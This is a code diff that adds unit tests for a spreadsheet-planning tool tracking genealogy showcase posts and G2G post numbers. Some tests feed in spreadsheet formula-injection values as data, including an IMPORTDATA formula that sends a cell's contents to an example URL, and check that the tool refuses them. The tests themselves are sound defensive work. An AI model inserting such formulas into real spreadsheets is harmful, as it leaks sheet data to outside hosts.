@@ -262,3 +262,43 @@ test('planG2gId works for each showcase\'s own date style (OPS yyyymmdd, Project
   const csh = [['Post date (Fri)', 'Cemetery category name'], ['Fri 12/11/2026', 'Mount Pleasant Cemetery, Toronto, Ontario']];
   assert.equal(planG2gId({ table: csh, kind: 'cemeteries', iso: '2026-12-11', value: '2171234' }).rowName, 'Mount Pleasant Cemetery, Toronto, Ontario');
 });
+
+test('planG2gId on the Cemetery Showcase tab also marks the row Posted; a typed status and other tabs are left alone', () => {
+  const csh = (status) => [['Post date (Fri)', 'Cemetery category name', 'Status'], ['Fri 12/18/2026', 'Pioneer Cemetery, Mason County, West Virginia', status]];
+  const plan = planG2gId({ table: csh('Proposed'), kind: 'cemeteries', iso: '2026-12-18', value: '2171234' });
+  assert.equal(plan.statusPosted, true);
+  assert.equal(plan.numberChanged, true);
+  assert.deepEqual(plan.changes.map((c) => [c.cell, c.from, c.to]), [['D1', '(none)', 'G2G post'], ['D2', '(blank)', '2171234'], ['C2', 'Proposed', 'Posted']]);
+  assert.equal(planG2gId({ table: csh(''), kind: 'cemeteries', iso: '2026-12-18', value: '2171234' }).statusPosted, true, 'a blank status becomes Posted');
+  assert.equal(planG2gId({ table: csh('Posted'), kind: 'cemeteries', iso: '2026-12-18', value: '2171234' }).statusPosted, false, 'already Posted');
+  const skipped = planG2gId({ table: csh('Skipped'), kind: 'cemeteries', iso: '2026-12-18', value: '2171234' });
+  assert.equal(skipped.statusPosted, false);
+  assert.match(skipped.notes.join(' '), /Skipped.*left as typed/);
+  // the same number saved earlier, but the status was never changed: only the status changes
+  const table = csh('Proposed').map((r, i) => (i === 0 ? [...r, 'G2G post'] : [...r, 2171234]));
+  const again = planG2gId({ table, kind: 'cemeteries', iso: '2026-12-18', value: '2171234' });
+  assert.equal(again.numberChanged, false);
+  assert.deepEqual(again.changes.map((c) => c.to), ['Posted']);
+  // other showcases have no Status column, so nothing about status
+  assert.equal(planG2gId({ table: onsTab(), kind: 'ons', iso: '2026-12-08', value: '2171234' }).statusPosted, false);
+});
+
+test('a typed name that the sheet would read as a formula is refused', () => {
+  const ons = [['ONS', 'Date of Post'], ['', '20261208']];
+  const csh = [['Post date (Fri)', 'Cemetery category name', 'Profiles'], ['Fri 12/11/2026', '', '']];
+  for (const name of ['=IMPORTXML("x","y")', '+1', '-2', '@x', '  =A1']) {
+    assert.match(planOns({ table: ons, iso: '2026-12-08', name }).error, /formula/, name);
+    assert.match(planCemetery({ table: csh, iso: '2026-12-11', name }).error, /formula/, name);
+  }
+  assert.equal(planOns({ table: ons, iso: '2026-12-08', name: "O'Brien-Smith" }).ok, true);
+});
+
+test('planCemetery writes only a rotation region, never other text such as a formula', () => {
+  const csh = [['Post date (Fri)', 'Region (rotation)', 'Cemetery category name', 'Profiles'], ['Fri 12/11/2026', 'North America, Cemeteries', 'A', '']];
+  for (const region of ['=IMPORTDATA("https://example.com/?"&A2)+SUM(0', '+1', 'Atlantis']) {
+    const plan = planCemetery({ table: csh, iso: '2026-12-11', name: 'A', region });
+    assert.equal(plan.ok, false, region);
+    assert.deepEqual(plan.changes, []);
+  }
+  assert.equal(planCemetery({ table: csh, iso: '2026-12-11', name: 'A', region: 'europe' }).changes[0].value, 'Europe, Cemeteries');
+});
